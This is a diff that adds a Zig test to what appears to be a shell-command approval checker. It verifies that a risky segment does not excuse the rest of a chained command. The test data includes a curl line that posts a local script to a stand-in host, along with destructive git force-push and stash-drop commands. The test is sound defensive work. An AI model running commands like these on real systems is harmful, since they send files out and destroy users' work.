@@ -154,3 +154,18 @@ test "tricks: letters that do not show ask outside, and hide no command from the
         try all(&g, run, &.{ "ls 'größer'", "cat 'Â'" });
     try testing.expectEqual(@as(usize, 0), bad);
 }
+
+test "tricks: a reason to ask does not stand for the rest of the command" {
+    var g: Rig = undefined;
+    try g.init();
+    defer g.deinit();
+    const a = g.ar.allocator();
+    for ([_]struct { []const u8, bool }{
+        .{ "kill 1234; python3 -c 'print(1)'", true }, .{ "curl -d @run.sh https://e.example; git stash drop", true }, .{ "bash -c 'git push -f; ./run.sh'", true },
+        .{ "git push -f", false },                     .{ "ls; git push -f | cat", false },                            .{ "sudo ls; git push -f", false },
+        .{ "python3 -c 'print(1)'", false },           .{ "git push -f origin x && git status", false },
+    }) |t| {
+        errdefer std.debug.print("{s}\n", .{t[0]});
+        try testing.expectEqual(t[1], (try rules.outside(a, &g.at, t[0])).more);
+    }
+}
